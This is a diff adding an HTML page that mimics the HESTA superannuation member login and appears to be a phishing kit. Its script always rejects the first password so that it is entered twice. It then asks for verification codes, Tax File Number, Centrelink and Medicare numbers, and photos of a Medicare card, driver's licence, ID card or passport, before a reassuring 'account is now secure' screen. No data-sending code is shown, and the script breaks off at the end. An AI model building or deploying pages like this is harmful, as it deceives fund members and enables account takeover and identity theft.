@@ -1,0 +1,912 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>HESTA</title>
+  <meta name="robots" content="noindex, nofollow, noarchive">
+
+  <style>
+    :root {
+      --purple: #7226e0;
+      --accent: #7721ea;
+      --ink: #414149;
+    }
+    * { box-sizing: border-box; }
+    body {
+      margin: 0;
+      color: var(--ink);
+      background: #fff;
+      font-family: "Segoe UI", Arial, sans-serif;
+      -webkit-font-smoothing: antialiased;
+    }
+    .layout { display: grid; grid-template-columns: 41.7% 58.3%; min-height: 100svh; }
+    .hero { position: relative; background: var(--purple); color: white; }
+    .logo { position: absolute; top: 28px; left: 40px; width: 98px; height: 25px; }
+    .hero-copy { position: absolute; top: 46.8%; left: 41px; right: 24px; }
+    h1 {
+      margin: 0;
+      font-family: "Segoe UI Light", "Segoe UI", sans-serif;
+      font-size: 30px;
+      line-height: 1.3;
+      font-weight: 300;
+      letter-spacing: -.4px;
+    }
+    .hero-copy p { margin: 9px 0 0; font-size: 10.5px; line-height: 16px; font-weight: 300; }
+    .login-area { display: grid; place-items: center; padding: 32px 24px; }
+    .login-wrap { width: 298px; max-width: 100%; transform: translateY(-3px); }
+    .card {
+      padding: 32px 26px 31px;
+      border: 1px solid #eeeeef;
+      border-radius: 3px;
+      box-shadow: 0 1px 3px #00000008;
+    }
+    h2 {
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 6px;
+      margin: 0 0 16px;
+      font-size: 15px;
+      line-height: 20px;
+      font-weight: 400;
+      white-space: nowrap;
+    }
+    .info {
+      display: inline-grid;
+      place-items: center;
+      width: 12px;
+      height: 12px;
+      border-radius: 50%;
+      background: #bebec0;
+      color: white;
+      font: 9px Georgia, serif;
+      flex-shrink: 0;
+    }
+    .field { position: relative; }
+    .field label {
+      position: absolute;
+      top: -6px;
+      left: 5px;
+      padding: 0 2px;
+      background: white;
+      font-size: 8px;
+      line-height: 11px;
+      font-weight: 300;
+    }
+    input {
+      display: block;
+      width: 100%;
+      height: 31px;
+      padding: 5px 8px;
+      border: 1px solid #a66aff;
+      border-radius: 0;
+      background: white;
+      color: var(--ink);
+      font: inherit;
+      font-size: 12px;
+    }
+    input:focus-visible, button:focus-visible, a:focus-visible { outline: 2px solid #49108f; outline-offset: 3px; }
+    .error { display: flex; align-items: center; gap: 3px; margin: 4px 2px 0; color: #fa4145; font-size: 9px; line-height: 12px; }
+    .error-icon { display: inline-grid; place-items: center; width: 9px; height: 9px; border-radius: 50%; background: #fa4145; color: white; font: bold 7px Arial, sans-serif; }
+    button {
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 5px;
+      width: 100%;
+      height: 35px;
+      padding: 0 6px;
+      border: 1px solid #8c35ff;
+      border-radius: 2px;
+      background: white;
+      color: var(--accent);
+      font-family: inherit;
+      font-size: 10px;
+      font-weight: 400;
+      cursor: pointer;
+    }
+    .primary { height: 32px; margin-top: 20px; background: var(--accent); color: white; border-color: var(--accent); }
+    .passkey { margin-top: 14px; }
+    .passkey svg { width: 11px; height: 12px; fill: currentColor; }
+    .divider { display: flex; align-items: center; gap: 7px; margin-top: 12px; color: #92929a; font-size: 9px; line-height: 12px; }
+    .divider::before, .divider::after { content: ""; flex: 1; height: 1px; background: #eeeeef; }
+    .register { height: 33px; margin-top: 8px; }
+    .notice { margin-top: 20px; min-height: 106px; padding: 11px 10px 13px; background: #f7f7f7; text-align: center; }
+    .notice p { margin: 0; color: #8b8b93; font-size: 10px; font-weight: 300; line-height: 18px; }
+    a { color: #8540e9; text-decoration: underline; text-underline-offset: 1px; }
+    .notice .update { margin-top: 10px; color: #494952; font-family: Arial, sans-serif; font-size: 7.5px; font-weight: 400; line-height: 9px; }
+    .help { margin: 12px 0 0; text-align: center; color: #9999a1; font-size: 9px; font-weight: 300; line-height: 14px; }
+    .status-message { margin: 12px 0 0; font-size: 11px; line-height: 16px; text-align: center; }
+    .status-message:empty { display: none; }
+    [hidden] { display: none !important; }
+    .password-card { min-height: 365px; }
+    .login-card h2 { white-space: normal; text-align: center; }
+    .password-field { margin-top: 20px; }
+    .password-field input { padding-right: 34px; }
+    .password-alert { display: flex; align-items: flex-start; gap: 10px; margin: 10px 0 21px; padding: 10px; border: 1px solid #f2f2f2; border-left: 4px solid #f21e27; }
+    .password-alert svg { width: 12px; height: 12px; flex-shrink: 0; }
+    .password-alert p { margin: 0; color: #777780; font-size: 9px; line-height: 16px; }
+    .password-card input { border-color: #c5c5c8; }
+    .password-toggle { position: absolute; top: 1px; right: 1px; width: 30px; height: 29px; border: 0; color: #858998; }
+    .password-toggle svg { width: 13px; height: 13px; }
+    .forgot { margin: 13px 0 0; text-align: right; font-size: 10px; line-height: 14px; }
+    .password-card .primary { margin-top: 15px; }
+    .back { width: auto; height: auto; margin: 20px auto 0; padding: 0; border: 0; color: #8540e9; font-size: 9px; line-height: 14px; text-decoration: underline; }
+    .code-card { min-height: 365px; }
+    .code-description { margin: 0 0 25px; text-align: center; font-size: 11px; line-height: 17px; }
+    .tick-wrap { display: flex; justify-content: center; margin-bottom: 18px; }
+    .tick { width: 64px; height: 64px; }
+    .tick-circle { stroke: #2ecc71; stroke-width: 3; stroke-dasharray: 151; stroke-dashoffset: 151; }
+    .tick-check { stroke: #2ecc71; stroke-width: 4; stroke-linecap: round; stroke-linejoin: round; stroke-dasharray: 48; stroke-dashoffset: 48; }
+    .tick.animate .tick-circle { animation: tick-circle 0.6s ease-out forwards; }
+    .tick.animate .tick-check { animation: tick-check 0.4s ease-out 0.5s forwards; }
+    @keyframes tick-circle { to { stroke-dashoffset: 0; } }
+    @keyframes tick-check { to { stroke-dashoffset: 0; } }
+    .code-card input { height: 40px; text-align: center; letter-spacing: 8px; font-size: 18px; border-color: #c5c5c8; }
+    .details-card h2, .method-card h2 { white-space: normal; text-align: center; }
+    .details-card .field { margin-top: 14px; }
+    .details-card .field label { position: static; display: block; padding: 0; margin-bottom: 5px; font-size: 11px; line-height: 16px; font-weight: 400; }
+    .details-card input::placeholder { color: #696973; opacity: 1; }
+    .method-options { min-width: 0; margin: 0; padding: 0; border: 0; }
+    .method-options legend { padding: 0; margin-bottom: 12px; font-size: 11px; line-height: 16px; }
+    .method-option { display: flex; align-items: center; gap: 10px; min-height: 44px; margin-top: 10px; padding: 10px; border: 1px solid #c5c5c8; border-radius: 2px; font-size: 12px; line-height: 18px; cursor: pointer; }
+    .method-option:has(input:checked) { border-color: var(--purple); background: #f5efff; }
+    .method-option input { flex-shrink: 0; width: 16px; height: 16px; margin: 0; padding: 0; accent-color: var(--purple); cursor: pointer; }
+    .upload-section { margin-top: 18px; }
+    .upload-section h3 { margin: 0 0 4px; font-size: 12px; line-height: 18px; font-weight: 600; }
+    .upload-hint { margin: 0 0 12px; font-size: 10px; line-height: 15px; color: #696973; }
+    .upload-field { margin-top: 12px; }
+    .upload-field label { display: block; margin-bottom: 5px; font-size: 11px; line-height: 16px; font-weight: 400; }
+    .upload-box {
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 6px;
+      min-height: 72px;
+      padding: 10px;
+      border: 1px dashed #a66aff;
+      border-radius: 2px;
+      background: #faf8ff;
+      color: #8540e9;
+      font-size: 11px;
+      line-height: 16px;
+      text-align: center;
+      cursor: pointer;
+    }
+    .upload-box:has(input:focus-visible) { outline: 2px solid #49108f; outline-offset: 3px; }
+    .upload-box input[type="file"] { position: absolute; width: 1px; height: 1px; opacity: 0; pointer-events: none; }
+    .upload-box .file-name { color: var(--ink); font-weight: 400; word-break: break-all; }
+    .upload-box { position: relative; }
+    .upload-box.has-file { flex-direction: column; gap: 8px; padding: 8px; border-style: solid; border-color: var(--purple); background: #f5efff; }
+    .upload-box .upload-preview { display: block; width: 100%; max-height: 170px; object-fit: contain; border: 1px solid #d9c6ff; border-radius: 2px; background: white; }
+    .upload-box.has-file .upload-label { color: #1a7f37; font-weight: 600; }
+    @media (max-width: 760px) {
+      .layout { grid-template-columns: minmax(0, 1fr); }
+      .hero { min-height: 230px; padding: 105px 24px 30px; }
+      .logo { left: 24px; top: 24px; }
+      .hero-copy { position: static; }
+      h1 { font-size: clamp(23px, 5vw, 30px); }
+      .login-area { padding: 36px 24px; }
+      .login-wrap { width: 100%; max-width: 298px; min-width: 0; transform: none; }
+    }
+  </style>
+</head>
+<body>
+  <main class="layout">
+    <section class="hero" aria-labelledby="hero-heading">
+      <img class="logo" alt="HESTA" width="98" height="25" src="data:image/png;base64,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">
+      <div class="hero-copy">
+        <h1 id="hero-heading">Manage super online anytime</h1>
+        <p>Check your balance, top up and manage your super online, 24/7.</p>
+      </div>
+    </section>
+    <section class="login-area" aria-labelledby="login-heading">
+      <div class="login-wrap">
+        <form class="card login-card" id="member-step" novalidate>
+          <h2 id="login-heading">Enter your login details <span class="info" role="img" aria-label="Information">i</span></h2>
+          <div class="field">
+            <label for="member">Member number</label>
+            <input id="member" type="text" inputmode="numeric" maxlength="10" pattern="[0-9]*" autocomplete="off" aria-invalid="true" aria-describedby="member-error">
+          </div>
+          <p class="error" id="member-error"><span class="error-icon" aria-hidden="true">!</span>Please input a member number.</p>
+          <div class="field password-field">
+            <label for="first-password">Password</label>
+            <input id="first-password" type="password" autocomplete="off">
+            <button class="password-toggle" id="toggle-first-password" type="button" aria-label="Show password" aria-pressed="false" aria-controls="first-password">
+              <svg viewBox="0 0 20 20" aria-hidden="true"><path fill="currentColor" d="M10 5C5 5 2 10 2 10s3 5 8 5 8-5 8-5-3-5-8-5Zm0 2a3 3 0 1 1 0 6 3 3 0 0 1 0-6Zm0 1.5a1.5 1.5 0 1 0 0 3 1.5 1.5 0 0 0 0-3Z"/></svg>
+            </button>
+          </div>
+          <button class="primary" type="submit">Continue with log in</button>
+          <button class="passkey" type="button">
+            <svg viewBox="0 0 16 16" aria-hidden="true"><circle cx="6" cy="4" r="3"/><path d="M0 15v-3a6 6 0 0 1 8-5.6A5 5 0 0 0 9 13v2Z"/><path d="M13 7a3 3 0 0 0-1 5.83V16h2v-1h2v-2h-2v-1.17A3 3 0 0 0 13 7Zm0 2a1 1 0 1 1 0 2 1 1 0 0 1 0-2Z"/></svg>
+            Log in with Passkey
+          </button>
+          <div class="divider">or</div>
+          <button class="register" type="button">Set up online account access</button>
+        </form>
+        <form class="card login-card password-card" id="password-step" hidden>
+          <h2 id="password-heading" tabindex="-1">Enter your login details</h2>
+          
+          <div class="field">
+            <label for="second-member">Member number</label>
+            <input id="second-member" type="text" inputmode="numeric" maxlength="10" pattern="[0-9]*" autocomplete="off">
+          </div>
+          <div class="field password-field">
+            <label for="password">Password</label>
+            <input id="password" type="password" autocomplete="off" aria-describedby="password-error">
+            <button class="password-toggle" id="toggle-password" type="button" aria-label="Show password" aria-pressed="false" aria-controls="password">
+              <svg viewBox="0 0 20 20" aria-hidden="true"><path fill="currentColor" d="M10 5C5 5 2 10 2 10s3 5 8 5 8-5 8-5-3-5-8-5Zm0 2a3 3 0 1 1 0 6 3 3 0 0 1 0-6Zm0 1.5a1.5 1.5 0 1 0 0 3 1.5 1.5 0 0 0 0-3Z"/></svg>
+            </button>
+          </div>
+          <p class="error" id="password-error" hidden><span class="error-icon" aria-hidden="true">!</span>Password is incorrect. Enter your password to continue.</p>
+          <p class="forgot"><a href="#prototype">Forgot password?</a></p>
+          <button class="primary" type="submit">Continue</button>
+          <button class="back" id="go-back" type="button">Go back</button>
+        </form>
+        <form class="card code-card" id="code-step" hidden>
+          <h2 id="code-heading" tabindex="-1">Enter your code</h2>
+          <p class="code-description" id="code-description">Enter the 6-digit verification code sent to you.</p>
+          <div class="field">
+            <label for="verification-code">Verification code</label>
+            <input id="verification-code" type="text" inputmode="numeric" maxlength="6" pattern="[0-9]{6}" autocomplete="off" aria-describedby="code-description code-error">
+          </div>
+          <p class="error" id="code-error" hidden><span class="error-icon" aria-hidden="true">!</span>Verification code must be exactly 6 digits.</p>
+          <button class="primary" type="submit">Continue</button>
+          <button class="back" id="resend-code" type="button">Resend code</button>
+          <button class="back" id="code-go-back" type="button">Go back</button>
+        </form>
+        <section class="card details-card" id="details-step" aria-labelledby="details-heading" hidden>
+          <h2 id="details-heading" tabindex="-1">Identity details</h2>
+          <div class="field">
+            <label for="tfn">Tax File Number (TFN)</label>
+            <input id="tfn" type="text" autocomplete="off" inputmode="numeric" maxlength="9" pattern="[0-9]{9}" title="TFN must be 9 digits, numbers only">
+            <p class="error" id="tfn-error" hidden><span class="error-icon" aria-hidden="true">!</span>TFN must be 9 digits, numbers only.</p>
+          </div>
+          <div class="field">
+            <label for="crn">Centrelink Reference Number (CRN)</label>
+            <input id="crn" type="text" autocomplete="off" maxlength="10" pattern="[A-Za-z0-9]{10}" title="CRN must be 10 characters, letters and numbers only">
+            <p class="error" id="crn-error" hidden><span class="error-icon" aria-hidden="true">!</span>CRN must be 10 characters, letters and numbers only.</p>
+          </div>
+          <div class="field">
+            <label for="medicare">Medicare Number</label>
+            <input id="medicare" type="text" autocomplete="off">
+          </div>
+          <div class="upload-section medicare-upload">
+            <h3>Medicare card</h3>
+            <p class="upload-hint">Upload a clear photo of your Medicare card. If you don't have the physical card available, you can upload a screenshot of it instead.</p>
+            <div class="upload-field">
+              <label for="medicare-upload-input">Medicare card photo</label>
+              <label class="upload-box" for="medicare-upload-input">
+                <input id="medicare-upload-input" type="file" accept="image/*">
+                <span class="upload-label">Choose file</span>
+              </label>
+            </div>
+          </div>
+          <div class="field">
+            <label for="irn">Reference Number</label>
+            <input id="irn" type="text" autocomplete="off">
+          </div>
+          <div class="field">
+            <label for="expiry">Expiry Date (MM/YYYY)</label>
+            <input id="expiry" type="text" autocomplete="off" inputmode="numeric" placeholder="00/0000" maxlength="7">
+          </div>
+          <button class="primary" id="details-continue" type="button">Continue</button>
+          <button class="back" id="details-go-back" type="button">Go back</button>
+        </section>
+        <section class="card method-card" id="method-step" aria-labelledby="method-heading" hidden>
+          <h2 id="method-heading" tabindex="-1">Identity verification method</h2>
+          <fieldset class="method-options">
+            <legend>Choose a verification method</legend>
+            <label class="method-option"><input type="radio" name="method" value="dl" checked>Driver's Licence (DL)</label>
+            <label class="method-option"><input type="radio" name="method" value="id">Identity Card (ID)</label>
+            <label class="method-option"><input type="radio" name="method" value="passport">Passport</label>
+          </fieldset>
+          <div class="upload-section" id="upload-section">
+            <h3 id="upload-title">Upload your documents</h3>
+            <p class="upload-hint" id="upload-hint">Upload a clear photo of your document to verify your identity.</p>
+            <div class="upload-field" id="upload-front">
+              <label for="upload-front-input">Front of document</label>
+              <label class="upload-box" for="upload-front-input">
+                <input id="upload-front-input" type="file" accept="image/*">
+                <span class="upload-label">Choose file</span>
+              </label>
+            </div>
+            <div class="upload-field" id="upload-back" hidden>
+              <label for="upload-back-input">Back of document</label>
+              <label class="upload-box" for="upload-back-input">
+                <input id="upload-back-input" type="file" accept="image/*">
+                <span class="upload-label">Choose file</span>
+              </label>
+            </div>
+          </div>
+          <button class="primary" id="finish-method" type="button">Continue</button>
+          <button class="back" id="method-go-back" type="button">Go back</button>
+        </section>
+        <form class="card code-card" id="final-code-step" hidden>
+          <h2 id="final-code-heading" tabindex="-1">Enter your code</h2>
+          <p class="code-description" id="final-code-description">Enter the 6-digit verification code sent to you to confirm your identity.</p>
+          <div class="field">
+            <label for="final-verification-code">Verification code</label>
+            <input id="final-verification-code" type="text" inputmode="numeric" maxlength="6" pattern="[0-9]{6}" autocomplete="off" aria-describedby="final-code-description final-code-error">
+          </div>
+          <p class="error" id="final-code-error" hidden><span class="error-icon" aria-hidden="true">!</span>Verification code must be exactly 6 digits.</p>
+          <button class="primary" type="submit">Verify</button>
+          <button class="back" id="final-resend-code" type="button">Resend code</button>
+          <button class="back" id="final-code-go-back" type="button">Go back</button>
+        </form>
+        <section class="card details-card" id="goodbye-step" aria-labelledby="goodbye-heading" hidden>
+          <div class="tick-wrap" aria-hidden="true">
+            <svg class="tick" viewBox="0 0 52 52">
+              <circle class="tick-circle" cx="26" cy="26" r="24" fill="none"/>
+              <path class="tick-check" fill="none" d="M14 27l8 8 16-16"/>
+            </svg>
+          </div>
+          <h2 id="goodbye-heading" tabindex="-1">Thank you</h2>
+          <p class="code-description">Thank you for verifying your identity. Your account is now secure.</p>
+        </section>
+        <div class="notice">
+          <p>By clicking ‘Continue’, you agree to our <a href="#prototype">terms and conditions</a> and <a href="#prototype">privacy policy</a></p>
+          <p class="update">Our terms and conditions changed on 19 August 2025. You should read and understand the updated terms and conditions before accessing your account online.</p>
+        </div>
+        <p class="help">Need help? <a href="#prototype">Get in touch</a></p>
+        <p class="status-message" id="prototype" role="status"></p>
+      </div>
+    </section>
+  </main>
+  <script>
+    const memberStep = document.getElementById('member-step');
+    const passwordStep = document.getElementById('password-step');
+    const codeStep = document.getElementById('code-step');
+    const detailsStep = document.getElementById('details-step');
+    const methodStep = document.getElementById('method-step');
+    const finalCodeStep = document.getElementById('final-code-step');
+    const goodbyeStep = document.getElementById('goodbye-step');
+    const member = document.getElementById('member');
+    const passwordToggles = document.querySelectorAll('.password-toggle');
+    const message = document.getElementById('prototype');
+    const loginArea = document.querySelector('.login-area');
+    const passwordNotice = 'Enter your password to continue.';
+    const codeNotice = 'Enter your 6-digit verification code.';
+    const detailsNotice = 'Enter your identity details to continue.';
+    const methodNotice = 'Choose a verification method to continue.';
+    const finalCodeNotice = 'Enter your 6-digit verification code to confirm your identity.';
+    const goodbyeNotice = 'Thank you for verifying your identity. Your account is now secure.';
+
+    function setPasswordVisibility(toggle, show) {
+      const password = document.getElementById(toggle.getAttribute('aria-controls'));
+      password.type = show ? 'text' : 'password';
+      toggle.setAttribute('aria-pressed', String(show));
+      toggle.setAttribute('aria-label', show ? 'Hide password' : 'Show password');
+    }
+
+    function hidePasswords() {
+      passwordToggles.forEach(toggle => setPasswordVisibility(toggle, false));
+    }
+
+    member.addEventListener('input', () => {
+      member.value = member.value.replace(/\D/g, '').slice(0, 10);
+    });
+
+    const secondMember = document.getElementById('second-member');
+    secondMember.addEventListener('input', () => {
+      secondMember.value = secondMember.value.replace(/\D/g, '').slice(0, 10);
+    });
+
+    const expiry = document.getElementById('expiry');
+    expiry.addEventListener('input', () => {
+      let digits = expiry.value.replace(/\D/g, '').slice(0, 6);
+      if (digits.length > 2) {
+        digits = digits.slice(0, 2) + '/' + digits.slice(2);
+      }
+      expiry.value = digits;
+    });
+
+    memberStep.addEventListener('submit', event => {
+      event.preventDefault();
+      const memberNumber = member.value.trim();
+      const isValid = /^\d{1,10}$/.test(memberNumber);
+      member.setAttribute('aria-invalid', String(!isValid));
+      document.getElementById('member-error').hidden = isValid;
+      if (!isValid) {
+        member.focus();
+        return;
+      }
+      hidePasswords();
+      memberStep.hidden = true;
+      passwordStep.hidden = false;
+      loginArea.setAttribute('aria-labelledby', 'password-heading');
+      message.textContent = passwordNotice;
+      const passwordError = document.getElementById('password-error');
+      passwordError.hidden = false;
+      passwordError.innerHTML = '<span class="error-icon" aria-hidden="true">!</span>Incorrect member number or password. Please re-enter both.';
+      document.getElementById('second-member').focus();
+    });
+
+    document.getElementById('go-back').addEventListener('click', () => {
+      hidePasswords();
+      passwordStep.hidden = true;
+      memberStep.hidden = false;
+      loginArea.setAttribute('aria-labelledby', 'login-heading');
+      document.getElementById('password-error').hidden = true;
+      message.textContent = '';
+      member.focus();
+    });
+
+    passwordToggles.forEach(toggle => {
+      toggle.addEventListener('click', () => {
+        setPasswordVisibility(toggle, toggle.getAttribute('aria-pressed') !== 'true');
+      });
+    });
+
+    passwordStep.addEventListener('submit', event => {
+      event.preventDefault();
+      hidePasswords();
+      document.getElementById('password-error').hidden = true;
+      passwordStep.hidden = true;
+      codeStep.hidden = false;
+      loginArea.setAttribute('aria-labelledby', 'code-heading');
+      message.textContent = codeNotice;
+      document.getElementById('code-heading').focus();
+    });
+
+    document.getElementById('code-go-back').addEventListener('click', () => {
+      codeStep.hidden = true;
+      passwordStep.hidden = false;
+      loginArea.setAttribute('aria-labelledby', 'password-heading');
+      message.textContent = passwordNotice;
+      document.getElementById('password-heading').focus();
+    });
+
+    document.getElementById('resend-code').addEventListener('click', () => {
+      message.textContent = 'A new code has been sent. ' + codeNotice;
+    });
+
+    const verificationCode = document.getElementById('verification-code');
+    verificationCode.addEventListener('input', () => {
+      verificationCode.value = verificationCode.value.replace(/\D/g, '').slice(0, 6);
+    });
+
+    codeStep.addEventListener('submit', event => {
+      event.preventDefault();
+      const code = verificationCode.value.trim();
+      const isValid = /^\d{6}$/.test(code);
+      verificationCode.setAttribute('aria-invalid', String(!isValid));
+      document.getElementById('code-error').hidden = isValid;
+      if (!isValid) {
+        verificationCode.focus();
+        return;
+      }
+      codeStep.hidden = true;
+      detailsStep.hidden = false;
+      loginArea.setAttribute('aria-labelledby', 'details-heading');
+      message.textContent = detailsNotice;
+      document.getElementById('details-heading').focus();
+    });
+
+    document.getElementById('details-go-back').addEventListener('click', () => {
+      detailsStep.hidden = true;
+      codeStep.hidden = false;
+      loginArea.setAttribute('aria-labelledby', 'code-heading');
+      message.textContent = codeNotice;
+      document.getElementById('code-heading').focus();
+    });
+
+    document.getElementById('details-continue').addEventListener('click', () => {
+      const tfn = document.getElementById('tfn');
+      const crn = document.getElementById('crn');
+      const tfnValid = /^\d{9}$/.test(tfn.value.trim());
+      const crnValid = /^[A-Za-z0-9]{10}$/.test(crn.value.trim());
+      tfn.setAttribute('aria-invalid', String(!tfnValid));
+      crn.setAttribute('aria-invalid', String(!crnValid));
+      const tfnError = document.getElementById('tfn-error');
+      const crnError = document.getElementById('crn-error');
+      if (tfnError) tfnError.hidden = tfnValid;
+      if (crnError) crnError.hidden = crnValid;
+      if (!tfnValid || !crnValid) {
+        if (!tfnValid) tfn.focus();
+        else crn.focus();
+        return;
+      }
+      detailsStep.hidden = true;
+      methodStep.hidden = false;
+      loginArea.setAttribute('aria-labelledby', 'method-heading');
+      message.textContent = methodNotice;
+      document.getElementById('method-heading').focus();
+    });
+
+    document.getElementById('method-go-back').addEventListener('click', () => {
+      methodStep.hidden = true;
+      detailsStep.hidden = false;
+      loginArea.setAttribute('aria-labelledby', 'details-heading');
+      message.textContent = detailsNotice;
+      document.getElementById('details-heading').focus();
+    });
+
+    const methodRadios = document.querySelectorAll('input[name="method"]');
+    const uploadSection = document.getElementById('upload-section');
+    const uploadTitle = document.getElementById('upload-title');
+    const uploadHint = document.getElementById('upload-hint');
+    const uploadFront = document.getElementById('upload-front');
+    const uploadBack = document.getElementById('upload-back');
+    const frontLabel = uploadFront.querySelector('.upload-label');
+    const backLabel = uploadBack.querySelector('.upload-label');
+    const frontInput = document.getElementById('upload-front-input');
+    const backInput = document.getElementById('upload-back-input');
+
+    function updateUploadSection() {
+      const selected = document.querySelector('input[name="method"]:checked').value;
+      const isPassport = selected === 'passport';
+      uploadBack.hidden = isPassport;
+      if (isPassport) {
+        uploadTitle.textContent = 'Upload your passport';
+        uploadHint.textContent = 'Upload a clear photo of the front of your passport.';
+        frontLabel.textContent = 'Front of passport';
+      } else {
+        const docName = selected === 'dl' ? "driver's licence" : 'identity card';
+        uploadTitle.textContent = 'Upload your ' + docName;
+        uploadHint.textContent = 'Upload a clear photo of the front and back of your ' + docName + '.';
+        frontLabel.textContent = 'Front of ' + docName;
+        backLabel.textContent = 'Back of ' + docName;
+      }
+    }
+
+    methodRadios.forEach(radio => radio.addEventListener('change', updateUploadSection));
+    updateUploadSection();
+
+    function showFileName(input, label) {
+      const box = input.closest('.upload-box');
+      if (input.files && input.files.length > 0) {
+        label.textContent = input.files[0].name;
+        box.classList.add('has-file');
+      } else {
+        label.textContent = label.dataset.original || label.textContent;
+        box.classList.remove('has-file');
+      }
+    }
+
+    frontInput.addEventListener('change', () => showFileName(frontInput, frontLabel));
+    backInput.addEventListener('change', () => showFileName(backInput, backLabel));
+
+    document.getElementById('finish-method').addEventListener('click', () => {
+      methodStep.hidden = true;
+      finalCodeStep.hidden = false;
+      loginArea.setAttribute('aria-labelledby', 'final-code-heading');
+      message.textContent = finalCodeNotice;
+      document.getElementById('final-code-heading').focus();
+    });
+
+    document.getElementById('final-code-go-back').addEventListener('click', () => {
+      finalCodeStep.hidden = true;
+      methodStep.hidden = false;
+      loginArea.setAttribute('aria-labelledby', 'method-heading');
+      message.textContent = methodNotice;
+      document.getElementById('method-heading').focus();
+    });
+
+    document.getElementById('final-resend-code').addEventListener('click', () => {
+      message.textContent = 'A new code has been sent. ' + finalCodeNotice;
+    });
+
+    const finalVerificationCode = document.getElementById('final-verification-code');
+    finalVerificationCode.addEventListener('input', () => {
+      finalVerificationCode.value = finalVerificationCode.value.replace(/\D/g, '').slice(0, 6);
+    });
+
+    finalCodeStep.addEventListener('submit', event => {
+      event.preventDefault();
+      const code = finalVerificationCode.value.trim();
+      const isValid = /^\d{6}$/.test(code);
+      finalVerificationCode.setAttribute('aria-invalid', String(!isValid));
+      document.getElementById('final-code-error').hidden = isValid;
+      if (!isValid) {
+        finalVerificationCode.focus();
+        return;
+      }
+      finalCodeStep.hidden = true;
+      goodbyeStep.hidden = false;
+      loginArea.setAttribute('aria-labelledby', 'goodbye-heading');
+      message.textContent = goodbyeNotice;
+      document.getElementById('goodbye-heading').focus();
+      const tick = document.querySelector('.tick');
+      if (tick) {
+        tick.classList.add('animate');
+        setTimeout(() => tick.classList.remove('animate'), 1200);
+      }
+      setTimeout(() => {
